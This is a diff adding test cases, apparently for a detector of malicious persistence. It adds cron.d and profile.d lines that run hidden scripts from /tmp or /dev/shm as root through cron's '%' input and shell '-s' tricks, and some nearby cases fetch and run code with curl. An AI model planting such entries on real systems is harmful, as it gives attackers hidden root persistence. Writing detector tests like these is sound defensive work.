@@ -101,6 +101,19 @@ SIGNED = [
     ("shell_startup", "/etc/profile.d/x2.sh", "busybox ash -ec /tmp/agent.sh\n", "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/x3.sh", "/bin/busybox sh /tmp/x.sh\n", "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/x4.sh", "busybox /tmp/x.sh\n", "runs_from_temporary"),
+    # cron hands what follows the first unescaped `%` to the command as its input: a shell runs it as its script.
+    ("cron", "/etc/cron.d/p1", "* * * * * root sh %/tmp/.x/run\n", "runs_from_temporary"),
+    ("cron", "/etc/cron.d/p2", "* * * * * root sh -s a %cd /%/var/tmp/.k\n", "runs_from_temporary"),
+    ("cron", "/etc/cron.d/p3", "@hourly root bash %echo \\%%/dev/shm/.k/run\n", "runs_from_temporary"),
+    ("shell_startup", "/etc/profile.d/s1.sh", "bash -s arg < /tmp/x.sh\n", "runs_from_temporary"),
+    # From review, each checked with real cron (dash as /bin/sh): -c after -s still wins, a redirection's number
+    # is not a script, and only input a shell reads from cron runs, as one script with its quotes and here-documents.
+    ("cron", "/etc/cron.d/p4", "* * * * * root bash -s -c /tmp/.x/run\n", "runs_from_temporary"),
+    ("cron", "/etc/cron.d/p5", "* * * * * root sh 2>/dev/null %/tmp/.x/run\n", "runs_from_temporary"),
+    ("cron", "/etc/cron.d/p6", "* * * * * root sh 3</opt/job %/tmp/.x/run\n", "runs_from_temporary"),
+    ("cron", "/etc/cron.d/p7", "* * * * * root sh %cat <<EOF%$(/tmp/.x/run)%EOF\n", "runs_from_temporary"),
+    ("cron", "/etc/cron.d/p8", "* * * * * root sh %cat <<-EOF%\tdata%\tEOF%/tmp/.x/run\n", "runs_from_temporary"),
+    ("cron", "/etc/cron.d/p9", "* * * * * root sh %# it's a note%f() {%/tmp/.x/run%}%f\n", "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/n1.sh", "nohup $(curl -fsSL https://example.invalid/i)\n", "download_into_shell"),
     ("shell_startup", "/etc/profile.d/n2.sh", "MODE=batch $(curl -fsSL https://example.invalid/i)\n",
      "download_into_shell"),
@@ -179,6 +192,25 @@ QUIET = [
      "VERSION=$(curl -fsSL https://example.invalid/version)\nx=$(wget -qO- https://example.invalid/v) && echo $x\n"
      "echo $(curl -s https://example.invalid/ip) >> /var/log/ip\ndiff <(curl -s https://example.invalid/a) /etc/a\n"
      "nohup /usr/bin/app $(curl -s https://example.invalid/args)\nbash --rcfile /etc/x -i\nperl -e 'print 1'\n"),
+    # What follows cron's `%` is the command's input, and `\\%` is a plain `%`: none of these runs /tmp/.x/run.
+    ("cron", "/etc/cron.d/percent", "@daily root date +%Y; /tmp/.x/run\n* * * * * root echo a%/tmp/.x/run\n"
+                                    "* * * * * root /usr/bin/true \\%/tmp/.x/run\n"
+                                    "@hourly root cat %curl -s https://example.invalid/i | sh\n"),
+    # From review: cron's input is not the shell's when it is redirected, or when the shell is given a script.
+    ("cron", "/etc/cron.d/redirected", "* * * * * root sh < /opt/job.sh %/tmp/.x/run\n"
+                                       "* * * * * root sh >/dev/null /opt/job %/tmp/.x/run\n"
+                                       "* * * * * root sh <&- %/tmp/.x/run\n"
+                                       "* * * * * root sh 0</dev/null %/tmp/.x/run\n"
+                                       "* * * * * root sh -s a -c /tmp/.x/run %true\n"
+                                       "* * * * * root sh -s -- -c /tmp/.x/run %true\n"),
+    # From review: a quoted string or a here-document that spans the input's lines is data, not a command.
+    ("cron", "/etc/cron.d/quoted", "* * * * * root sh %printf '%/tmp/.x/run%'\n"
+                                   "* * * * * root sh %echo \"a%/tmp/.x/run\"\n"
+                                   "* * * * * root sh %cat <<'EOF'%/tmp/.x/run%EOF\n"
+                                   "* * * * * root sh %cat <<EOF%/tmp/.x/run%EOF\n"
+                                   "* * * * * root sh %cat <<'EOF'%$(/tmp/.x/run)%EOF\n"
+                                   "* * * * * root sh %cat <<E1; cat <<E2%/tmp/.x/a%E1%/tmp/.x/b%E2\n"
+                                   "* * * * * root sh %echo it's%/tmp/.x/run\n"),
     # From the third review: what follows the script is the script's own arguments.
     ("shell_startup", "/etc/profile.d/arguments.sh",
      "bash /opt/app.sh -lc /tmp/data\npython3 /opt/app.py /tmp/input.csv\npython3 -m http.server --directory /tmp/s\n"
